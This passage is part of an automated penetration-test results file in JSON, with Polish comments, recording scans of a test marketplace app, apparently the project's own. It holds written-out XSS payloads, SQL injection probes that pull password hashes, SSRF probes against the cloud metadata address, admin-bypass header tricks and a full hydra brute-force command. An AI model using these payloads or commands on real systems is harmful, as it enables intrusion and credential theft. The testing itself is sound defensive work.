ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /api/listings?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?q= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)\n\n--- /api/listings?search= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY (JSON response — nie renderowany jako HTML)",
+        "error": null,
+        "extra": {}
+      },
+      "T03": {
+        "id": "T03",
+        "name": "CSRF na Route Handler",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:45.820832",
+        "ended_at": "2026-05-27T23:19:46.121252",
+        "duration_seconds": 0.30042481422424316,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "✓ Zalogowano jako user1",
+          "Wariant master: /api/contact nie istnieje (to Server Action)"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano jako user1\nWariant master: /api/contact nie istnieje (to Server Action)",
+        "error": null,
+        "extra": {}
+      },
+      "T04": {
+        "id": "T04",
+        "name": "CSRF na Server Action",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:46.121878",
+        "ended_at": "2026-05-27T23:19:46.527189",
+        "duration_seconds": 0.40531229972839355,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "✓ Zalogowano jako user1",
+          "Nie znaleziono Server Action ID — pomijam test"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano jako user1\nNie znaleziono Server Action ID — pomijam test",
+        "error": "Nie znaleziono Server Action ID",
+        "extra": {}
+      },
+      "T05": {
+        "id": "T05",
+        "name": "SQL injection",
+        "category": "OWASP A05:2025 (Injection)",
+        "stride": [
+          "T",
+          "I",
+          "E"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:46.527431",
+        "ended_at": "2026-05-27T23:19:46.829110",
+        "duration_seconds": 0.301682710647583,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "confirmed_payloads": [],
+          "baseline_response_time": 0.002063751220703125,
+          "sqlmap_available": true
+        },
+        "steps_taken": [
+          "=== Etap 1: szybkie sondy ===",
+          "Baseline: HTTP 200, time=0.00s",
+          "\nPayload: %'--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %'; SELECT 1--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' OR '1'='1...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' OR '1'='2...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' OR pg_sleep(3) IS NULL--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...",
+          "  HTTP 200, time=0.00s",
+          "\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...",
+          "  HTTP 200, time=0.00s",
+          "\nsqlmap dostępny: True"
+        ],
+        "manual_commands": [],
+        "raw_output": "=== Etap 1: szybkie sondy ===\nBaseline: HTTP 200, time=0.00s\n\nPayload: %'--...\n  HTTP 200, time=0.00s\n\nPayload: %'; SELECT 1--...\n  HTTP 200, time=0.00s\n\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...\n  HTTP 200, time=0.00s\n\nPayload: %' OR '1'='1...\n  HTTP 200, time=0.00s\n\nPayload: %' OR '1'='2...\n  HTTP 200, time=0.00s\n\nPayload: %' OR pg_sleep(3) IS NULL--...\n  HTTP 200, time=0.00s\n\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...\n  HTTP 200, time=0.00s\n\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...\n  HTTP 200, time=0.00s\n\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...\n  HTTP 200, time=0.00s\n\nsqlmap dostępny: True",
+        "error": null,
+        "extra": {}
+      },
+      "T06": {
+        "id": "T06",
+        "name": "SSRF",
+        "category": "OWASP A01:2025 (Broken Access Control — SSRF)",
+        "stride": [
+          "I",
+          "T"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:46.829490",
+        "ended_at": "2026-05-27T23:19:48.332974",
+        "duration_seconds": 1.5034880638122559,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "successful_targets": [],
+          "variant_tests": "master",
+          "control_status": 200
+        },
+        "steps_taken": [
+          "Kontrola: HTTP 200",
+          "\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---",
+          "HTTP 200, time=0.3s",
+          "  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}",
+          "🟢 Brak sygnałów SSRF",
+          "\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---",
+          "HTTP 200, time=0.4s",
+          "  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}",
+          "🟢 Brak sygnałów SSRF",
+          "\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---",
+          "HTTP 200, time=0.3s",
+          "  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}",
+          "🟢 Brak sygnałów SSRF"
+        ],
+        "manual_commands": [],
+        "raw_output": "Kontrola: HTTP 200\n\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---\nHTTP 200, time=0.3s\n  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}\n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---\nHTTP 200, time=0.4s\n  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}\n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---\nHTTP 200, time=0.3s\n  Body (182B): {\"rate\":null,\"raw\":{\"success\":false,\"error\":{\"code\":101,\"type\":\"missing_access_key\",\"info\":\"You have not supplied an API Access Key. [Required format: access_key=YOUR_ACCESS_KEY]\"}}}\n🟢 Brak sygnałów SSRF",
+        "error": null,
+        "extra": {}
+      },
+      "T07": {
+        "id": "T07",
+        "name": "IDOR",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "I",
+          "E"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:48.333542",
+        "ended_at": "2026-05-27T23:19:48.939665",
+        "duration_seconds": 0.6061253547668457,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "successful_operations": [],
+          "victim_listing_id": "f91ea648-a8b1-4c1d-9ff6-d9fc09e13607"
+        },
+        "steps_taken": [
+          "✓ Zalogowano user1",
+          "POST /api/listings → HTTP 201",
+          "User1 utworzył ogłoszenie: f91ea648-a8b1-4c1d-9ff6-d9fc09e13607",
+          "✓ Zalogowano user2",
+          "\n[READ] HTTP 200",
+          "[EDIT] HTTP 403: {\"error\":\"Forbidden\"}",
+          "[DELETE] HTTP 403",
+          "\n🟢 ODPORNY: edit/delete odrzucone"
+        ],
+        "manual_commands": [],
+        "raw_output": "✓ Zalogowano user1\nPOST /api/listings → HTTP 201\nUser1 utworzył ogłoszenie: f91ea648-a8b1-4c1d-9ff6-d9fc09e13607\n✓ Zalogowano user2\n\n[READ] HTTP 200\n[EDIT] HTTP 403: {\"error\":\"Forbidden\"}\n[DELETE] HTTP 403\n\n🟢 ODPORNY: edit/delete odrzucone",
+        "error": null,
+        "extra": {}
+      },
+      "T08": {
+        "id": "T08",
+        "name": "Admin bypass",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "E"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:48.939913",
+        "ended_at": "2026-05-27T23:19:49.289984",
+        "duration_seconds": 0.35007548332214355,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "accessible_paths": []
+        },
+        "steps_taken": [
+          "GET /admin [no-session] -> 307",
+          "GET /admin [x-middleware-subrequest] -> 307",
+          "GET /admin [Next-Router-Prefetch,RSC] -> 307",
+          "GET /admin [X-Forwarded-Host] -> 307",
+          "GET /admin/users [no-session] -> 307",
+          "GET /admin/users [x-middleware-subrequest] -> 307",
+          "GET /admin/users [Next-Router-Prefetch,RSC] -> 307",
+          "GET /admin/users [X-Forwarded-Host] -> 307",
+          "GET /admin/listings [no-session] -> 307",
+          "GET /admin/listings [x-middleware-subrequest] -> 307",
+          "GET /admin/listings [Next-Router-Prefetch,RSC] -> 307",
+          "GET /admin/listings [X-Forwarded-Host] -> 307",
+          "GET /api/admin/users [no-session] -> 404",
+          "GET /api/admin/users [x-middleware-subrequest] -> 404",
+          "GET /api/admin/users [Next-Router-Prefetch,RSC] -> 404",
+          "GET /api/admin/users [X-Forwarded-Host] -> 404",
+          "GET /api/admin/listings [no-session] -> 404",
+          "GET /api/admin/listings [x-middleware-subrequest] -> 404",
+          "GET /api/admin/listings [Next-Router-Prefetch,RSC] -> 404",
+          "GET /api/admin/listings [X-Forwarded-Host] -> 404",
+          "✓ Zalogowano jako user1 do testu admin bypass",
+          "GET /admin [normal-user] -> 307",
+          "GET /admin/users [normal-user] -> 307",
+          "GET /admin/listings [normal-user] -> 307"
+        ],
+        "manual_commands": [],
+        "raw_output": "GET /admin [no-session] -> 307\nGET /admin [x-middleware-subrequest] -> 307\nGET /admin [Next-Router-Prefetch,RSC] -> 307\nGET /admin [X-Forwarded-Host] -> 307\nGET /admin/users [no-session] -> 307\nGET /admin/users [x-middleware-subrequest] -> 307\nGET /admin/users [Next-Router-Prefetch,RSC] -> 307\nGET /admin/users [X-Forwarded-Host] -> 307\nGET /admin/listings [no-session] -> 307\nGET /admin/listings [x-middleware-subrequest] -> 307\nGET /admin/listings [Next-Router-Prefetch,RSC] -> 307\nGET /admin/listings [X-Forwarded-Host] -> 307\nGET /api/admin/users [no-session] -> 404\nGET /api/admin/users [x-middleware-subrequest] -> 404\nGET /api/admin/users [Next-Router-Prefetch,RSC] -> 404\nGET /api/admin/users [X-Forwarded-Host] -> 404\nGET /api/admin/listings [no-session] -> 404\nGET /api/admin/listings [x-middleware-subrequest] -> 404\nGET /api/admin/listings [Next-Router-Prefetch,RSC] -> 404\nGET /api/admin/listings [X-Forwarded-Host] -> 404\n✓ Zalogowano jako user1 do testu admin bypass\nGET /admin [normal-user] -> 307\nGET /admin/users [normal-user] -> 307\nGET /admin/listings [normal-user] -> 307",
+        "error": null,
+        "extra": {}
+      },
+      "T09": {
+        "id": "T09",
+        "name": "Cache poisoning ISR",
+        "category": "OWASP A08:2025 (Software & Data Integrity Failures)",
+        "stride": [
+          "T"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:49.290517",
+        "ended_at": "2026-05-27T23:19:49.370725",
+        "duration_seconds": 0.08020997047424316,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "found_endpoint": false,
+          "unauthenticated_access": false,
+          "correct_token_status": null,
+          "paths_tested": [
+            "/api/revalidate",
+            "/api/revalidate/",
+            "/api/revalidate?secret="
+          ]
+        },
+        "steps_taken": [
+          "\n--- Test: POST http://app:3000/api/revalidate ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404",
+          "\n--- Test: POST http://app:3000/api/revalidate/ ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404",
+          "\n--- Test: POST http://app:3000/api/revalidate?secret= ---",
+          "  [no token] -> HTTP 404",
+          "  [wrong token] -> HTTP 404",
+          "  [GET] -> HTTP 404"
+        ],
+        "manual_commands": [],
+        "raw_output": "\n--- Test: POST http://app:3000/api/revalidate ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404\n\n--- Test: POST http://app:3000/api/revalidate/ ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404\n\n--- Test: POST http://app:3000/api/revalidate?secret= ---\n  [no token] -> HTTP 404\n  [wrong token] -> HTTP 404\n  [GET] -> HTTP 404",
+        "error": null,
+        "extra": {}
+      },
+      "T10": {
+        "id": "T10",
+        "name": "Brak security headers",
+        "category": "OWASP A02:2025 (Security Misconfiguration)",
+        "stride": [
+          "T",
+          "I"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:49.371075",
+        "ended_at": "2026-05-27T23:19:49.377386",
+        "duration_seconds": 0.006312370300292969,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "score": 0,
+          "grade": "F",
+          "headers": {
+            "Content-Security-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Strict-Transport-Security": {
+              "present": false,
+              "value": null
+            },
+            "X-Frame-Options": {
+              "present": false,
+              "value": null
+            },
+            "X-Content-Type-Options": {
+              "present": false,
+              "value": null
+            },
+            "Referrer-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Permissions-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Opener-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Embedder-Policy": {
+              "present": false,
+              "value": null
+            },
+            "Cross-Origin-Resource-Policy": {
+              "present": false,
+              "value": null
+            }
+          }
+        },
+        "steps_taken": [
+          "Score: 0/100, Grade: F",
+          "Present: 0/9",
+          "Missing: Content-Security-Policy, Strict-Transport-Security, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy, Cross-Origin-Opener-Policy, Cross-Origin-Embedder-Policy, Cross-Origin-Resource-Policy",
+          "  ⚠ Brakujące: Content-Security-Policy, Strict-Transport-Security, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy, Cross-Origin-Opener-Policy, Cross-Origin-Embedder-Policy, Cross-Origin-Resource-Policy"
+        ],
+        "manual_commands": [],
+        "raw_output": "Score: 0/100, Grade: F\n\n{\n  \"Content-Security-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Strict-Transport-Security\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"X-Frame-Options\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"X-Content-Type-Options\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Referrer-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Permissions-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Opener-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Embedder-Policy\": {\n    \"present\": false,\n    \"value\": null\n  },\n  \"Cross-Origin-Resource-Policy\": {\n    \"present\": false,\n    \"value\": null\n  }\n}",
+        "error": null,
+        "extra": {}
+      },
+      "T11": {
+        "id": "T11",
+        "name": "Brute force login",
+        "category": "OWASP A07:2025 (Authentication Failures)",
+        "stride": [
+          "S"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:49.377798",
+        "ended_at": "2026-05-27T23:19:50.068153",
+        "duration_seconds": 0.6903579235076904,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "hydra": {
+            "tool": "hydra",
+            "password_found": false,
+            "hydra_output": " 23:19:49\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/auth/callback/credentials:email=jan@nextmarket.test&password=^PASS^&csrfToken=CSRF&callbackUrl=/&json=true:H=Content-Type: application/x-www-form-urlencoded:F=error\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:19:49\n[ERROR] could not resolve address: app:3000\n"
+          },
+          "rate_limit": {
+            "attempts": 200,
+            "duration_seconds": 0.21,
+            "throughput_per_second": 960.28,
+            "status_distribution": {
+              "200": 0,
+              "302": 200,
+              "401": 0,
+              "429": 0,
+              "other": 0
+            },
+            "blocked_429": 0,
+            "block_rate_percent": 0.0,
+            "average_response_ms": 9.3,
+            "no_rate_limit": true
+          }
+        },
+        "steps_taken": [
+          "=== Hydra brute-force ===",
+          "Running: hydra -l jan@nextmarket.test -P /tmp/hydra-wordlist.txt app:3000 http-post-form /api/auth/callback/credentials:email=jan@nextmarket.test&password=^PASS^&csrfToken=CSRF&callbackUrl=/&json=true:H=Content-Type: application/x-www-form-urlencoded:F=error -t 4 -f -I -o /tmp/hydra-out.txt",
+          "Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:19:49\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/auth/callback/credentials:email=jan@nextmarket.test&password=^PASS^&csrfToken=CSRF&callbackUrl=/&json=true:H=Content-Type: application/x-www-form-urlencoded:F=error\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:19:49\n[ERROR] could not resolve address: app:3000\n",
+          "🟢 Hydra: wszystkie próby odrzucone",
+          "\n=== Rate limiting check (Python) ===",
+          "\nWykonano 200 prób w 0.2s",
+          "Rozkład: {'200': 0, '302': 200, '401': 0, '429': 0, 'other': 0}",
+          "Zablokowanych (429): 0 (0.0%)",
+          "Brak rate limitu: True"
+        ],
+        "manual_commands": [],
+        "raw_output": "=== Hydra brute-force ===\nRunning: hydra -l jan@nextmarket.test -P /tmp/hydra-wordlist.txt app:3000 http-post-form /api/auth/callback/credentials:email=jan@nextmarket.test&password=^PASS^&csrfToken=CSRF&callbackUrl=/&json=true:H=Content-Type: application/x-www-form-urlencoded:F=error -t 4 -f -I -o /tmp/hydra-out.txt\nHydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:19:49\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/auth/callback/credentials:email=jan@nextmarket.test&password=^PASS^&csrfToken=CSRF&callbackUrl=/&json=true:H=Content-Type: application/x-www-form-urlencoded:F=error\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:19:49\n[ERROR] could not resolve address: app:3000\n\n🟢 Hydra: wszystkie próby odrzucone\n\n=== Rate limiting check (Python) ===\n\nWykonano 200 prób w 0.2s\nRozkład: {'200': 0, '302': 200, '401': 0, '429': 0, 'other': 0}\nZablokowanych (429): 0 (0.0%)\nBrak rate limitu: True",
+        "error": null,
+        "extra": {}
+      },
+      "T12": {
+        "id": "T12",
+        "name": "Dependency vulnerabilities",
+        "category": "OWASP A03:2025 (Software Supply Chain Failures)",
+        "stride": [
+          "T",
+          "I",
+          "E"
+        ],
+        "variant": "master",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:19:50.068579",
+        "ended_at": "2026-05-27T23:19:56.359816",
+        "duration_seconds": 6.291239976882935,
+        "exploited": true,
+        "severity": "high",
+        "evidence": {
+          "tools_used": [
+            "osv-scanner",
+            "cyclonedx"
+          ],
+          "vulnerabilities": {
+            "critical": 0,
+            "high": 1,
+            "medium": 7,
+            "low": 1,
+            "total": 9
+          }
+        },
+        "steps_taken": [
+          "OSV-Scanner: 0 crit, 1 high, 7 med, 1 low",
+          "CycloneDX: SBOM wygenerowany (1664083 bytes)"
+        ],
+        "manual_commands": [],
+        "raw_output": "OSV-Scanner: 0 crit, 1 high, 7 med, 1 low\nCycloneDX: SBOM wygenerowany (1664083 bytes)",
+        "error": null,
+        "extra": {}
+      }
+    },
+    "summary": {
+      "variant": "master",
+      "target": "http://app:3000",
+      "mode": "auto",
+      "total_scenarios": 13,
+      "exploited": 4,
+      "by_severity": {
+        "critical": 1,
+        "high": 3,
+        "medium": 0,
+        "low": 0,
+        "none": 9
+      },
+      "scenarios": [
+        {
+          "id": "T01",
+          "name": "Stored XSS",
+          "exploited": true,
+          "severity": "critical",
+          "duration": 0.4643380641937256,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T02",
+          "name": "Reflected XSS",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.20736193656921387,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T03",
+          "name": "CSRF na Route Handler",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.30042481422424316,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T04",
+          "name": "CSRF na Server Action",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.40531229972839355,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T05",
+          "name": "SQL injection",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.301682710647583,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T06",
+          "name": "SSRF",
+          "exploited": false,
+          "severity": "none",
+          "duration": 1.5034880638122559,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T07",
+          "name": "IDOR",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.6061253547668457,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T08",
+          "name": "Admin bypass",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.35007548332214355,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T09",
+          "name": "Cache poisoning ISR",
+          "exploited": false,
+          "severity": "none",
+          "duration": 0.08020997047424316,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T10",
+          "name": "Brak security headers",
+          "exploited": true,
+          "severity": "high",
+          "duration": 0.006312370300292969,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T11",
+          "name": "Brute force login",
+          "exploited": true,
+          "severity": "high",
+          "duration": 0.6903579235076904,
+          "has_manual_commands": false
+        },
+        {
+          "id": "T12",
+          "name": "Dependency vulnerabilities",
+          "exploited": true,
+          "severity": "high",
+          "duration": 6.291239976882935,
+          "has_manual_commands": false
+        },
+        {
+          "id": "P01",
+          "name": "Core Web Vitals",
+          "exploited": false,
+          "severity": "none",
+          "duration": 416.4313540458679,
+          "has_manual_commands": false
+        }
+      ]
+    }
+  },
+  "hardened": {
+    "scenarios": {
+      "P01": {
+        "id": "P01",
+        "name": "Core Web Vitals",
+        "category": "Performance",
+        "stride": [
+          "P"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:32.902513",
+        "ended_at": "2026-05-27T23:34:22.237390",
+        "duration_seconds": 409.33488869667053,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "pages": {
+            "/": {
+              "lcp": 3183.21,
+              "inp": null,
+              "cls": 0.0,
+              "fcp": 2039.76,
+              "tbt": 16.17,
+              "ttfb": 4,
+              "si": 3070,
+              "performance_score": 91.0,
+              "valid_runs": 5,
+              "_raw": {
+                "lcp": {
+                  "median": 3183.21,
+                  "stdev": 24.13,
+                  "raw": [
+                    3183.21,
+                    3231.81,
+                    3183.81,
+                    3179.0,
+                    3170.6
+                  ],
+                  "n": 5
+                },
+                "inp": {
+                  "median": null,
+                  "stdev": null,
+                  "raw": [],
+                  "n": 0
+                },
+                "cls": {
+                  "median": 0.0,
+                  "stdev": 0.0,
+                  "raw": [
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0
+                  ],
+                  "n": 5
+                },
+                "fcp": {
+                  "median": 2039.76,
+                  "stdev": 13.25,
+                  "raw": [
+                    2053.67,
+                    2055.49,
+                    2039.76,
+                    2034.62,
+                    2023.95
+                  ],
+                  "n": 5
+                },
+                "tbt": {
+                  "median": 16.17,
+                  "stdev": 14.09,
+                  "raw": [
